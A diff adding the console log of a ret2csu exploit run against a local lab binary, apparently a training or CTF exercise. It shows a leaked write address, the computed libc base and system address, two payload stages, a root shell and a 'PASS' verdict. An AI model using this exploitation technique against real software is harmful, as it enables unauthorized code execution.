@@ -1,0 +1,26 @@
+[*] write@plt=0x400430 write@got=0x601018
+[*] read@plt =0x400440  main=0x400587  bss=0x601240
+[*] CSU_POP=0x40061a CSU_CALL=0x400600
+[*] 运行时 libc /lib/x86_64-linux-gnu/libc.so.6 buildid=12b87db2df813df96f66d6f02dd18ea5c8b7cf8d
+[*]   write +0x114940  system +0x50d00
+[x] Starting local process '/root/lab2/work/level5/level5'
+[+] Starting local process '/root/lab2/work/level5/level5': pid 9543
+[+] 泄漏 write = 0x7f0454cef940
+[+] libc base  = 0x7f0454bdb000
+[+] system     = 0x7f0454c2bd00
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 17B
+[x] Receiving all data: 56B
+[x] Receiving all data: 69B
+[+] Receiving all data: Done (69B)
+[*] Stopped process '/root/lab2/work/level5/level5' (pid 9543)
+RET2CSU_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+Hello, World
+
+阶段1 载荷 264 字节，阶段2 载荷 384 字节
+
+==== 结论 ====
+ret2csu 两次调用后拿到 shell : True
+RESULT: PASS
